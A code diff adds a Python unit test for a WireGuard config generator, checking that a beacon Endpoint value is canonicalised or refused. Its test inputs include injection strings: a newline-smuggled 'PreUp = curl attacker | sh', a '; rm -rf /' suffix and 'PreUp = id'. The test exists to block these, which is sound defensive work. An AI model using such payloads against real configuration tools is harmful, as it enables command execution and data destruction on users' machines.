@@ -111,6 +111,31 @@ def test_golden_wg0_conf_with_beacon():
     assert_golden("wg0-with-beacon", _render(nat))
 
 
+def test_beacon_endpoint_canonicalised_or_refused():
+    """F-4 (t_f7bba1a6): the beacon Endpoint is canonicalised at emission;
+    anything that could forge a wg-quick line is refused (block omitted),
+    never interpolated raw."""
+    from client_wireguard import beacon_conf
+
+    # canonical IPv4 and strict hostname forms pass
+    block = beacon_conf("198.51.100.9:3478")
+    assert block and "Endpoint = 198.51.100.9:3478" in block
+    block = beacon_conf("relay.example:3478")
+    assert block and "Endpoint = relay.example:3478" in block
+    # injection attempts refused -> None
+    for evil in ("evil:3478\nPreUp = curl attacker | sh",
+                 "relay.example:3478; rm -rf /",
+                 "relay.example:99999",
+                 "", None, 12345, "no-port"):
+        assert beacon_conf(evil) is None, evil
+    # generate_conf omits the beacon block entirely on a bad endpoint,
+    # peers untouched
+    conf = _render({"beacon_endpoint": "evil:1\nPreUp = id", "aims": {}})
+    assert "beacon" not in conf.lower()
+    assert "PreUp" not in conf
+    assert "[Peer]" in conf  # real peers still rendered
+
+
 def test_golden_wg0_conf_flag_off_unchanged():
     """nat_traversal OFF: byte-identical to the pre-S4 rendering."""
     from client_wireguard import generate_conf
